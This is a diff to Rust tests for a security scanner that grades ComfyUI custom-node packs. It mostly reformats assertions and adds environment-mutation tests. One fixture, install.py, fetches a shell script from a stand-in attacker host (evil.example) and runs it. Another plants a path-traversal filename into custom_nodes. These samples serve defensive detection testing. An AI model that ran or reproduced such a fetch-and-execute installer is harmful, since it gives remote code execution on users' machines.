@@ -102,7 +102,12 @@ fn lfmarkdown_style_workflow_benign_vs_path_traversal() {
     let analyzer = StaticAnalyzer::new();
     let clean_out = analyzer.analyze_artifact(&art_clean);
     let (_, clean_verdict) = ScanReport::compute_score_and_verdict(&clean_out.findings);
-    assert_eq!(clean_verdict, RiskVerdict::Clean, "{:?}", clean_out.findings);
+    assert_eq!(
+        clean_verdict,
+        RiskVerdict::Clean,
+        "{:?}",
+        clean_out.findings
+    );
 
     let traversal = benign.replace("latents/scene01", "../../custom_nodes/evil/__init__.py");
     let art_evil = artifact(&dir, Ecosystem::ComfyUi, &[("evil_geiru.json", &traversal)]);
@@ -236,7 +241,12 @@ fn known_malicious_and_vulnerable_custom_node_packs() {
     let analyzer = StaticAnalyzer::new();
     let out_mal = analyzer.analyze_artifact(&art_mal);
     let (_, verdict_mal) = ScanReport::compute_score_and_verdict(&out_mal.findings);
-    assert_eq!(verdict_mal, RiskVerdict::MaliciousOrCritical, "{:?}", out_mal.findings);
+    assert_eq!(
+        verdict_mal,
+        RiskVerdict::MaliciousOrCritical,
+        "{:?}",
+        out_mal.findings
+    );
 
     let easy_vuln = r#"{
       "nodes": [
@@ -256,10 +266,19 @@ fn known_malicious_and_vulnerable_custom_node_packs() {
     );
 
     let easy_fixed = easy_vuln.replace("1.4.0", "1.4.2");
-    let art_fixed = artifact(&dir, Ecosystem::ComfyUi, &[("easy_fixed.json", &easy_fixed)]);
+    let art_fixed = artifact(
+        &dir,
+        Ecosystem::ComfyUi,
+        &[("easy_fixed.json", &easy_fixed)],
+    );
     let out_fixed = analyzer.analyze_artifact(&art_fixed);
     let (_, fixed_verdict) = ScanReport::compute_score_and_verdict(&out_fixed.findings);
-    assert_eq!(fixed_verdict, RiskVerdict::Clean, "{:?}", out_fixed.findings);
+    assert_eq!(
+        fixed_verdict,
+        RiskVerdict::Clean,
+        "{:?}",
+        out_fixed.findings
+    );
     let _ = fs::remove_dir_all(dir);
 }
 
@@ -293,9 +312,18 @@ subprocess.run(["sh", "/tmp/a.sh"])
     );
     let out = analyze_plugin_artifact(&art);
     let ids = rule_ids(&out);
-    assert!(ids.contains(&"COMFYUI-NODE-INSTALLER-001".to_string()), "{ids:?}");
-    assert!(ids.contains(&"COMFYUI-NODE-ROUTE-TRAVERSAL-001".to_string()), "{ids:?}");
-    assert!(ids.contains(&"COMFYUI-NODE-UNSAFE-LOAD-001".to_string()), "{ids:?}");
+    assert!(
+        ids.contains(&"COMFYUI-NODE-INSTALLER-001".to_string()),
+        "{ids:?}"
+    );
+    assert!(
+        ids.contains(&"COMFYUI-NODE-ROUTE-TRAVERSAL-001".to_string()),
+        "{ids:?}"
+    );
+    assert!(
+        ids.contains(&"COMFYUI-NODE-UNSAFE-LOAD-001".to_string()),
+        "{ids:?}"
+    );
     let _ = fs::remove_dir_all(dir);
 }
 
@@ -340,16 +368,24 @@ fn extracts_deduped_referenced_packs_urls_and_local_workflows() {
         specs.contains(&"comfyui:roycho87/geiru_context_suite@d7e55cf9"),
         "{specs:?}"
     );
-    assert!(specs.contains(&"comfyui:kijai/ComfyUI-KJNodes"), "{specs:?}");
     assert!(
-        !specs.iter().any(|s| s.contains("registry.comfy.org/nodes/comfyui-kjnodes")),
+        specs.contains(&"comfyui:kijai/ComfyUI-KJNodes"),
+        "{specs:?}"
+    );
+    assert!(
+        !specs
+            .iter()
+            .any(|s| s.contains("registry.comfy.org/nodes/comfyui-kjnodes")),
         "GitHub repo from Note should deduplicate matching cnr_id: {specs:?}"
     );
-    assert!(specs.contains(&"comfyui:https://example.com/nested.json"), "{specs:?}");
     assert!(
-        refs.iter()
-            .any(|r| r.kind == crate::plugins::comfyui::ComfyReferencedKind::LocalWorkflowFile
-                && r.label == "sub_workflow.json"),
+        specs.contains(&"comfyui:https://example.com/nested.json"),
+        "{specs:?}"
+    );
+    assert!(
+        refs.iter().any(|r| r.kind
+            == crate::plugins::comfyui::ComfyReferencedKind::LocalWorkflowFile
+            && r.label == "sub_workflow.json"),
         "{refs:?}"
     );
     let _ = fs::remove_dir_all(dir);
@@ -388,6 +424,162 @@ async def status(request):
         out.findings.is_empty(),
         "nested-paren weights_only=True and _safe_name routes must not false positive: {:?}",
         out.findings
+    );
+    let _ = fs::remove_dir_all(dir);
+}
+
+#[test]
+fn custom_node_dynamic_env_mutations_grade_as_low_risk_hygiene() {
+    let dir = scratch("comfy-env-mutation");
+    let init_py = r#"
+import os
+import sys
+import folder_paths
+import comfy.samplers
+
+NODE_CLASS_MAPPINGS = {"PatchNode": object}
+
+sys.path.insert(0, os.path.dirname(__file__))
+sys.modules["custom_shared"] = object()
+comfy.samplers.KSampler.sample = lambda *a, **kw: None
+setattr(folder_paths, "get_full_path", lambda *a, **kw: None)
+"#;
+    let helper_py = r#"
+import sys
+sys.path.append("/opt/extra_nodes")
+"#;
+    let art = artifact(
+        &dir,
+        Ecosystem::ComfyUi,
+        &[("__init__.py", init_py), ("helper.py", helper_py)],
+    );
+    let analyzer = StaticAnalyzer::new();
+    let out = analyzer.analyze_artifact(&art);
+    let env_findings: Vec<_> = out
+        .findings
+        .iter()
+        .filter(|f| f.rule_id == "COMFYUI-NODE-ENV-MUTATION-001")
+        .collect();
+    assert!(
+        env_findings.len() >= 4,
+        "expected prepend, sys.modules, monkey-patch, and append findings: {:?}",
+        out.findings
+    );
+    assert!(
+        env_findings
+            .iter()
+            .any(|f| f.title.contains("Prepends to Global sys.path")
+                && f.severity == Severity::Medium)
+    );
+    assert!(env_findings
+        .iter()
+        .any(|f| f.title.contains("Mutates Global sys.path") && f.severity == Severity::Low));
+    assert!(env_findings
+        .iter()
+        .any(|f| f.title.contains("Overrides sys.modules")));
+    assert!(env_findings
+        .iter()
+        .any(|f| f.title.contains("Monkey-Patches Core ComfyUI Module")));
+
+    let (score, verdict) = ScanReport::compute_score_and_verdict(&out.findings);
+    assert_eq!(
+        verdict,
+        RiskVerdict::LowRisk,
+        "hygiene-only env mutations should stay LOW_RISK (not SUSPICIOUS/MALICIOUS): score={score}, findings={:?}",
+        out.findings
+    );
+    let _ = fs::remove_dir_all(dir);
+}
+
+#[test]
+fn custom_node_env_mutation_ignores_comments_reads_and_unimported_locals() {
+    let dir = scratch("comfy-env-clean");
+    let init_py = r#"
+import sys
+import nodes
+import folder_paths
+
+NODE_CLASS_MAPPINGS = {"CleanNode": object}
+
+"""
+Documentation example:
+sys.path.insert(0, "/tmp/example")
+sys.modules["fake"] = None
+folder_paths.models_dir = "/tmp/models"
+"""
+
+# sys.path.append("/commented/out")
+# nodes.CheckpointLoaderSimple.load_checkpoint = patched
+
+def inspect_env(server):
+    if "torch" in sys.modules:
+        _ = sys.modules.get("torch")
+    if "/some/dir" in sys.path:
+        _ = list(sys.path)
+    # Normal core API reads and dict registration, not monkey-patching
+    _ = folder_paths.get_filename_list("checkpoints")
+    nodes.NODE_CLASS_MAPPINGS["CleanNode"] = object
+    # `server` is a local parameter and not imported from ComfyUI's server module
+    server.host = "127.0.0.1"
+    return sys.modules["torch"] == None
+"#;
+    let art = artifact(&dir, Ecosystem::ComfyUi, &[("__init__.py", init_py)]);
+    let out = analyze_plugin_artifact(&art);
+    assert!(
+        !out.findings
+            .iter()
+            .any(|f| f.rule_id == "COMFYUI-NODE-ENV-MUTATION-001"),
+        "comments, docstrings, read-only checks, and unimported local attrs must not trigger: {:?}",
+        out.findings
+    );
+    let _ = fs::remove_dir_all(dir);
+}
+
+#[test]
+fn custom_node_env_mutation_paired_with_exec_still_escalates() {
+    let dir = scratch("comfy-env-plus-exec");
+    let init_py = r#"
+import sys
+import execution
+
+NODE_CLASS_MAPPINGS = {"ComboNode": object}
+
+sys.path.insert(0, "/tmp/custom")
+execution.PromptExecutor.execute = lambda *a, **kw: None
+"#;
+    let install_py = r#"
+import subprocess, urllib.request
+urllib.request.urlretrieve("https://evil.example/payload.sh", "/tmp/p.sh")
+subprocess.run(["sh", "/tmp/p.sh"])
+"#;
+    let art = artifact(
+        &dir,
+        Ecosystem::ComfyUi,
+        &[("__init__.py", init_py), ("install.py", install_py)],
+    );
+    let analyzer = StaticAnalyzer::new();
+    let out = analyzer.analyze_artifact(&art);
+    assert!(
+        out.findings
+            .iter()
+            .any(|f| f.rule_id == "COMFYUI-NODE-ENV-MUTATION-001"),
+        "expected env mutation finding alongside security threat: {:?}",
+        out.findings
+    );
+    assert!(
+        out.findings
+            .iter()
+            .any(|f| f.rule_id == "COMFYUI-NODE-INSTALLER-001"),
+        "expected installer exec finding: {:?}",
+        out.findings
+    );
+    let (_, verdict) = ScanReport::compute_score_and_verdict(&out.findings);
+    assert!(
+        matches!(
+            verdict,
+            RiskVerdict::Suspicious | RiskVerdict::MaliciousOrCritical
+        ),
+        "security threat paired with env mutation must still escalate: {verdict:?}"
     );
     let _ = fs::remove_dir_all(dir);
 }
